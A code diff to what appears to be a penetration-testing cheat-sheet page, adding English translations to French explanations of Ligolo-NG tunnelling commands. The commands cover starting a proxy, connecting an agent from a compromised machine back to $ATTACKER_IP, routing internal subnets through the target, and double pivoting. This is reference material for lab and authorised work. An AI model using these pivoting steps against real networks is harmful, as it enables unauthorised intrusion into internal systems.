@@ -1,6 +1,9 @@
 "use client";
 
+import { T } from "@/components/T";
+import { useLanguage } from "@/components/LanguageProvider";
 export default function LigoloPage() {
+  const { lang } = useLanguage();
   type CommandItem = {
     cmd: string;
     why: string;
@@ -19,11 +22,11 @@ export default function LigoloPage() {
       commands: [
         {
           cmd: "sudo ip tuntap add user root mode tun ligolo\nsudo ip link set ligolo up",
-          why: "Crée et active l'interface TUN ligolo sur l'attaquant. À faire une seule fois par session.",
+          why: lang === "fr" ? "Crée et active l'interface TUN ligolo sur l'attaquant. À faire une seule fois par session." : "Creates and brings up the ligolo TUN interface on the attacker. Only once per session.",
         },
         {
           cmd: "sudo ip link delete ligolo",
-          why: "Supprime l'interface en fin de mission (nettoyage).",
+          why: lang === "fr" ? "Supprime l'interface en fin de mission (nettoyage)." : "Removes the interface at the end of the engagement (cleanup).",
         },
       ],
     },
@@ -33,7 +36,7 @@ export default function LigoloPage() {
       commands: [
         {
           cmd: "./proxy -selfcert",
-          why: "Lance le proxy sur 0.0.0.0:11601 avec un certificat autosigné (adapté au lab).",
+          why: lang === "fr" ? "Lance le proxy sur 0.0.0.0:11601 avec un certificat autosigné (adapté au lab)." : "Starts the proxy on 0.0.0.0:11601 with a self-signed certificate (fine for a lab).",
         },
       ],
     },
@@ -43,7 +46,7 @@ export default function LigoloPage() {
       commands: [
         {
           cmd: "./agent --connect $ATTACKER_IP:11601 --ignore-cert --retry",
-          why: "Connecte l'agent depuis la machine compromise vers le proxy. --retry maintient la connexion.",
+          why: lang === "fr" ? "Connecte l'agent depuis la machine compromise vers le proxy. --retry maintient la connexion." : "Connects the agent from the compromised machine to the proxy. --retry keeps the connection alive.",
         },
       ],
     },
@@ -53,19 +56,19 @@ export default function LigoloPage() {
       commands: [
         {
           cmd: "ligolo-ng » session",
-          why: "Liste les sessions actives en attente de sélection.",
+          why: lang === "fr" ? "Liste les sessions actives en attente de sélection." : "Lists the active sessions waiting to be selected.",
         },
         {
           cmd: "ligolo-ng » 1",
-          why: "Sélectionne la session numéro 1.",
+          why: lang === "fr" ? "Sélectionne la session numéro 1." : "Selects session number 1.",
         },
         {
           cmd: "ligolo-ng » ifconfig",
-          why: "Affiche les interfaces réseau de la machine compromise, utile pour cartographier les subnets internes.",
+          why: lang === "fr" ? "Affiche les interfaces réseau de la machine compromise, utile pour cartographier les subnets internes." : "Shows the compromised machine's network interfaces, handy for mapping internal subnets.",
         },
         {
           cmd: "ligolo-ng » start",
-          why: "Lance le tunnel sur l'interface ligolo. Le trafic routé vers ligolo passe par la cible.",
+          why: lang === "fr" ? "Lance le tunnel sur l'interface ligolo. Le trafic routé vers ligolo passe par la cible." : "Starts the tunnel on the ligolo interface. Traffic routed to ligolo goes through the target.",
         },
       ],
     },
@@ -75,15 +78,15 @@ export default function LigoloPage() {
       commands: [
         {
           cmd: "sudo ip route add $SUBNET dev ligolo",
-          why: "Route un subnet interne via l'interface ligolo pour l'atteindre depuis l'attaquant.",
+          why: lang === "fr" ? "Route un subnet interne via l'interface ligolo pour l'atteindre depuis l'attaquant." : "Routes an internal subnet through the ligolo interface to reach it from the attacker.",
         },
         {
           cmd: "ip route list",
-          why: "Vérifie les routes actives pour confirmer que le subnet est bien accessible.",
+          why: lang === "fr" ? "Vérifie les routes actives pour confirmer que le subnet est bien accessible." : "Checks the active routes to confirm the subnet is reachable.",
         },
         {
           cmd: "sudo ip route del $SUBNET dev ligolo",
-          why: "Retire une route quand elle n'est plus nécessaire.",
+          why: lang === "fr" ? "Retire une route quand elle n'est plus nécessaire." : "Removes a route once it's no longer needed.",
         },
       ],
     },
@@ -93,19 +96,19 @@ export default function LigoloPage() {
       commands: [
         {
           cmd: "sudo ip tuntap add user root mode tun ligolo2\nsudo ip link set ligolo2 up",
-          why: "Crée une seconde interface TUN pour pivoter depuis une deuxième machine compromise.",
+          why: lang === "fr" ? "Crée une seconde interface TUN pour pivoter depuis une deuxième machine compromise." : "Creates a second TUN interface to pivot from a second compromised machine.",
         },
         {
           cmd: "ligolo-ng » listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp",
-          why: "Ouvre un listener sur l'agent (machine 1) qui redirige vers le proxy. Permet à l'agent 2 de s'y connecter.",
+          why: lang === "fr" ? "Ouvre un listener sur l'agent (machine 1) qui redirige vers le proxy. Permet à l'agent 2 de s'y connecter." : "Opens a listener on the agent (machine 1) that forwards to the proxy. Lets agent 2 connect to it.",
         },
         {
           cmd: "ligolo-ng » tunnel_start --tun ligolo2",
-          why: "Lance le tunnel sur l'interface ligolo2 pour la session du second agent.",
+          why: lang === "fr" ? "Lance le tunnel sur l'interface ligolo2 pour la session du second agent." : "Starts the tunnel on the ligolo2 interface for the second agent's session.",
         },
         {
           cmd: "sudo ip route add $SUBNET2 dev ligolo2",
-          why: "Route le subnet du troisième segment via ligolo2.",
+          why: lang === "fr" ? "Route le subnet du troisième segment via ligolo2." : "Routes the third segment's subnet through ligolo2.",
         },
       ],
     },
@@ -120,9 +123,9 @@ export default function LigoloPage() {
         <h1 className="text-2xl font-semibold tracking-tight text-foreground sm:text-3xl">
           Ligolo-NG
         </h1>
-        <p className="mt-3 text-sm leading-7 text-muted-foreground">
+        <p className="mt-3 text-sm leading-7 text-muted-foreground"><T fr={<>
           Tunnel TUN kernel-space, routing de subnets internes et double pivot.
-        </p>
+        </>} en={<>Kernel-space TUN tunnel, routing internal subnets and double pivots.</>} /></p>
       </header>
 
       <section className="space-y-4">
